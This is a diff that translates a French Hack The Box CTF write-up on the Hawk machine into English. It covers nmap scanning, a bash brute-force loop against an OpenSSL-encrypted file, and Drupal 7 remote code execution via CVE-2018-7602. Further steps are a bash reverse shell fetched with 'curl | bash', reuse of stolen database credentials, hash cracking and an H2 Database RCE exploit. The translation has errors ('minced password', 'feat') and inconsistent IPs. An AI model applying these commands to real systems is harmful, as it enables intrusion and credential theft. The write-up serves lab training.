@@ -32,23 +32,23 @@ layout:
 * H2 Database Exploitation
 {% endhint %}
 
-## Reconnaissance
+## Recognition
 
-**Création de l'espace de travail :**
+**Workspace Setup:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+Set up the workspace by creating three folders to store important content, exploits, and Nmap reconnaissance results.
 
 <figure><img src="../../../.gitbook/assets/image (2667).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible
+Checking VPN connection to ensure stable communication with the target machine
 
 <figure><img src="../../../.gitbook/assets/image (2668).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Open Port Discovery with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap.
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory.
 
 ```bash
 nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.102 -oG allPorts
@@ -56,15 +56,15 @@ nmap -p- --open -sS -n -Pn -vvv --min-rate 5000 10.10.10.102 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2669).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Open Port Analysis with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (21,22,80,5435,9092)
+Using the extractPorts function to in a concise format display open ports and copy them into the clipboard (21,22,80,5435,9092)
 
 <figure><img src="../../../.gitbook/assets/image (2670).png" alt=""><figcaption></figcaption></figure>
 
-#### Scan de la version des ports avec Nmap:
+#### Port Version Scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
 nmap -sCV -p21,22,80,5435,9092 10.10.10.102 -oN targeted
@@ -74,19 +74,19 @@ nmap -sCV -p21,22,80,5435,9092 10.10.10.102 -oN targeted
 
 ### Port 21 - FTP
 
-Nous nous connectons en tant qu'utilisateur **anonymous** et découvrons un fichier caché nommé `.drupal.txt.enc`.
+We connect as a **anonymous** user and discover a hidden file called `.drupal.txt.enc`.
 
 <figure><img src="../../../.gitbook/assets/image (2672).png" alt=""><figcaption></figcaption></figure>
 
 ## Brute Force - Openssh (.enc)
 
-> L'extension **.enc** indique généralement un fichier **chiffré** (encrypted). Elle est utilisée pour signifier que le contenu du fichier a été protégé par un algorithme de chiffrement, rendant les données illisibles sans la clé ou le mot de passe approprié. Ces fichiers peuvent contenir n'importe quel type de données (texte, images, vidéos, etc.) et sont couramment utilisés pour sécuriser des informations sensibles.
+> The **.enc** extension usually indicates a **coded** file (encrypted). It is used to mean that the content of the file has been protected by an encryption algorithm, making the data unreadable without the appropriate key or password. These files can contain any type of data (text, images, videos, etc.) and are commonly used to secure sensitive information.
 
-Le fichier `.enc` est chiffré avec un algorithme **AES-256-CBC** et encodé en **Base64**.
+The `.enc` file is encrypted with an algorithm **AES-256-CBC** and encoded in **Base64**.
 
 <figure><img src="../../../.gitbook/assets/image (2673).png" alt=""><figcaption></figcaption></figure>
 
-**Étape 1 : Décodage Base64**
+**Step 1: Decoding Base64**
 
 ```bash
 cat .drupal.txt.enc | base64 -d > file_decoded.enc
@@ -94,9 +94,9 @@ cat .drupal.txt.enc | base64 -d > file_decoded.enc
 
 <figure><img src="../../../.gitbook/assets/image (2674).png" alt=""><figcaption></figcaption></figure>
 
-**Étape 2 : Décryptage avec OpenSSL**
+**Step 2: Decryption with OpenSSL**
 
-Pour déchiffrer le fichier, nous avons besoin d'un mot de passe. Voici la commande pour tenter un décryptage manuel :
+To decipher the file, we need a password. Here is the command to attempt manual decryption:
 
 ```bash
 openssl enc -aes-256-cbc -d -in .drupal.txt.enc -out .drupal.txt -base64
@@ -104,9 +104,9 @@ openssl enc -aes-256-cbc -d -in .drupal.txt.enc -out .drupal.txt -base64
 
 <figure><img src="../../../.gitbook/assets/image (2675).png" alt=""><figcaption></figcaption></figure>
 
-**Étape 3 : Script d'automatisation pour brute force**
+**Step 3: Automation Script for brute force**
 
-Nous utilisons un script Bash pour tester une liste de mots de passe (exemple : `rockyou.txt`).
+We use a Bash script to test a password list (e.g. `rockyou.txt`).
 
 ```bash
 #!/bin/bash
@@ -130,15 +130,15 @@ for password in $(cat /usr/share/wordlists/rockyou.txt); do
 done; tput cnorm
 ```
 
-**Résultat :**
+**Result:**
 
-Le mot de passe trouvé est : **friends**
+The password found is: **friends**
 
 <figure><img src="../../../.gitbook/assets/image (2676).png" alt=""><figcaption></figcaption></figure>
 
-#### **Message décrypté**
+#### **Decrypted message**
 
-Le fichier décrypté contient un nouveau mot de passe :
+The decrypted file contains a new password:
 
 ```bash
 openssl enc -aes-256-cbc -d -in .drupal.txt.enc -out .drupal.txt -base64
@@ -162,15 +162,15 @@ whatweb 10.10.10.102
 
 <figure><img src="../../../.gitbook/assets/image (2678).png" alt=""><figcaption></figcaption></figure>
 
-**Authentification - Accès avec mot de passe**
+**Authentification - Access with password**
 
-On tente de se connecter avec le mot de passe `PencilKeyboardScanner123` pour l'utilisateur `admin` et l'authentification réussit.
+Try to connect with the `PencilKeyboardScanner123` password for the user `admin` and authentication succeeds.
 
 <figure><img src="../../../.gitbook/assets/image (867).png" alt=""><figcaption></figcaption></figure>
 
 ### Reverse Shell - Drupal 7
 
-Nous allons utiliser le script suivant pour exécuter des commandes sur un serveur Drupal de version inférieure à 7 (CVE-2018-7602) :
+We will use the following script to execute commands on a Drupal server of less than 7 (CVE-2018-7602):
 
 {% embed url="https://github.com/pimps/CVE-2018-7600/blob/master/drupa7-CVE-2018-7602.py" %}
 
@@ -178,32 +178,32 @@ Nous allons utiliser le script suivant pour exécuter des commandes sur un serve
 python3 drupa7-CVE-2018-7602.py admin PencilKeyboardScanner123 http://10.10.10.102 -c "id" -f "passthru"
 ```
 
-Cette commande permet d'exécuter la commande `id` sur le serveur.
+This command allows you to execute the `id` command on the server.
 
 <figure><img src="../../../.gitbook/assets/image (869).png" alt=""><figcaption></figcaption></figure>
 
-**Accès au serveur**\
-Pour établir un accès au serveur, nous devons nous mettre en écoute sur le port 443 avec `nc`
+**Access to server**\
+To establish access to the server, we need to listen to port 443 with `nc`
 
 ```bash
 nc -nvlp 443
 ```
 
-Ensuite, on crée un fichier `index.html` avec le contenu suivant pour établir un reverse shell :
+Then you create a `index.html` file with the following content to establish a shell reverse:
 
 ```bash
 #!/bin/bash 
 bash -i >& /dev/tcp/10.10.14.30/443 0>&1
 ```
 
-**Serveur web et exécution de la commande**\
-Lance un serveur HTTP avec Python :
+**Web server and order execution**\
+Launches an HTTP server with Python:
 
 ```bash
 python3 -m http.server 80 
 ```
 
-Puis, envoie la commande suivante pour télécharger et exécuter le script :
+Then send the following command to download and run the script:
 
 ```bash
 curl http://10.10.14.3 | bash
@@ -216,7 +216,7 @@ python3 drupa7-CVE-2018-7602.py admin PencilKeyboardScanner123 http://10.10.10.1
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (870).png" alt=""><figcaption></figcaption></figure></div>
 
 **Traitement terminal**\
-Pour gérer le terminal, on utilise les commandes suivantes :
+To manage the terminal, the following commands are used:
 
 ```bash
 script /dev/null -c bash
@@ -235,20 +235,20 @@ stty rows 44 columns 184
 
 ## **Privilege Escalation**
 
-En explorant le répertoire web situé à `/var/www/html`, on remarque plusieurs fichiers de configuration. Parmi eux, un fichier intéressant est identifié :
+By exploring the web directory at `/var/www/html`, you can see several configuration files. Among them, an interesting file is identified:
 
 <figure><img src="../../../.gitbook/assets/image (2680).png" alt=""><figcaption></figcaption></figure>
 
 **Chemin :** `sites/default/settings.php`
 
-En examinant ce fichier, on trouve des informations sensibles:
+In reviewing this file, we find sensitive information:
 
 * Username: drupal
 * Password: drupal4hawk
 
 <figure><img src="../../../.gitbook/assets/image (2679).png" alt=""><figcaption></figcaption></figure>
 
-Ces identifiants permettent de se connecter à la base de données MySQL. Pour cela, on utilise les commandes suivantes :
+These credentials connect to the MySQL database. To do this, the following commands are used:
 
 ```bash
 mysql -u drupal -p
@@ -256,20 +256,20 @@ mysql -u drupal -p
 
 <figure><img src="../../../.gitbook/assets/image (2681).png" alt=""><figcaption></figcaption></figure>
 
-Après avoir saisi le mot de passe, on liste toutes les bases de données disponibles, et ensuite, on sélectionne la base de données associée à Drupal :
+After entering the password, all available databases are listed, and then the database associated with Drupal is selected:
 
 ```sql
 show databases;
 use drupal;
 ```
 
-Une fois dans la base, on explore le contenu de la table `users` pour chercher des informations intéressantes :
+Once in the database, we explore the content of the `users` table to find interesting information:
 
 ```
 SELECT * FROM users;
 ```
 
-Dans cette table, on trouve un mot de passe haché, associé à un utilisateur :
+In this table, we find a minced password associated with a user:
 
 <figure><img src="../../../.gitbook/assets/image (2682).png" alt=""><figcaption></figcaption></figure>
 
@@ -277,66 +277,66 @@ Dans cette table, on trouve un mot de passe haché, associé à un utilisateur :
 
 ### Brute Force John - Hash Password
 
-Utiliser John pour casser le hash du mot de passe
+Use John to break the password hash
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt hash
 ```
 
-Cependant, dans ce cas particulier, aucune correspondance n'a été trouvée dans le fichier de mots de passe `rockyou.txt`.
+However, in this particular case, no match was found in the `rockyou.txt` passwordlist.
 
 ### Escaping Python to Normal Bash
 
-Nous avons accédé au serveur en tant qu'utilisateur `daniel` avec un mot de passe associé à la base de données (dans cet exemple, **drupal4hawk**). Voici la commande pour se connecter :
+We accessed the server as a `daniel` user with a password associated with the database (in this example, **drupal4hawk**). Here is the command to connect:
 
 ```bash
 ssh daniel@10.10.10.182
 ```
 
-Mot de passe : **drupal4hawk**
+Password: **drupal4hawk**
 
-Une fois connecté, nous sommes directement dans un interprète Python.
+Once connected, we are directly in a Python interpreter.
 
 <figure><img src="../../../.gitbook/assets/image (865).png" alt=""><figcaption></figcaption></figure>
 
-Pour revenir à un shell Bash normal, nous pouvons utiliser le module `os` de Python pour exécuter une commande Bash. Voici les étapes :
+To return to a normal Bash shell, we can use Python's `os` module to execute a Bash command. Here are the steps:
 
 1.  Importer le module `os` :
 
     ```python
     import os
     ```
-2.  Exécuter un shell Bash :
+2.  Run a Bash shell:
 
     ```python
     os.system('/bin/bash')
     ```
 
-Cela vous permettra d'accéder à un shell Bash normal depuis l'interprète Python.
+This will allow you to access a normal Bash shell from the Python interpreter.
 
 <figure><img src="../../../.gitbook/assets/image (866).png" alt=""><figcaption></figcaption></figure>
 
 ## Explotation H2 Database
 
-**Analyse des ports ouverts**
+** Analysis of open ports**
 
-Pour commencer, nous listons les ports ouverts en interne à l'aide de la commande suivante :
+To begin with, we list open ports internally using the following command:
 
 ```bash
 netstat -tuln
 ```
 
-Nous identifions que le port **8082** est ouvert et héberge un service. En l'analysant, nous découvrons qu'il s'agit d'un CMS de base de données : **H2 Database**.
+We identify that port **8082** is open and hosts a service. By analyzing it, we discover that it is a database CMS: **H2 Database**.
 
 <figure><img src="../../../.gitbook/assets/image (2683).png" alt=""><figcaption></figcaption></figure>
 
-Pour accéder à ce service depuis notre machine, nous effectuons un port forwarding avec **SSH**, redirigeant le port interne 8082 vers le port 8082 de notre machine locale :
+To access this service from our machine, we perform a forwarding port with **SSH**, redirecting the internal port 8082 to port 8082 of our local machine:
 
 <figure><img src="../../../.gitbook/assets/image (2684).png" alt=""><figcaption></figcaption></figure>
 
 ### Port Forwarding
 
-Pour accéder à ce service depuis notre machine, nous effectuons un port forwarding avec **SSH**, redirigeant le port interne 8082 vers le port 8082 de notre machine locale :
+To access this service from our machine, we perform a forwarding port with **SSH**, redirecting the internal port 8082 to port 8082 of our local machine:
 
 ```bash
 ssh -L 8082:127.0.0.1:8082 daniel@10.10.10.102
@@ -346,7 +346,7 @@ ssh -L 8082:127.0.0.1:8082 daniel@10.10.10.102
 
 <figure><img src="../../../.gitbook/assets/image (2685).png" alt=""><figcaption></figcaption></figure>
 
-Nous utilisons **searchsploit** pour rechercher des vulnérabilités connues associées à H2 Database :
+We use **searchsploit** to search for known vulnerabilities associated with H2 Database:
 
 <figure><img src="../../../.gitbook/assets/image (2687).png" alt=""><figcaption></figcaption></figure>
 
@@ -354,7 +354,7 @@ Nous utilisons **searchsploit** pour rechercher des vulnérabilités connues ass
 searchsploit -m java/webapps/45506.py
 ```
 
-Nous trouvons un exploit intéressant permettant l'exécution de commandes à distance :
+We find an interesting feat allowing remote command execution:
 
 ```bash
 python3 45506.py -H 127.0.0.1:8082
@@ -364,7 +364,7 @@ python3 45506.py -H 127.0.0.1:8082
 
 ### Flag root.txt :)
 
-Le script nous permet d'exécuter des commandes sur la machine cible. En naviguant dans le système, nous récupérons le **flag root.txt**. 🎉
+The script allows us to execute commands on the target machine. By navigating the system, we recover the **flag root.txt**. 
 
 <figure><img src="../../../.gitbook/assets/image (2688).png" alt="" width="563"><figcaption></figcaption></figure>
 
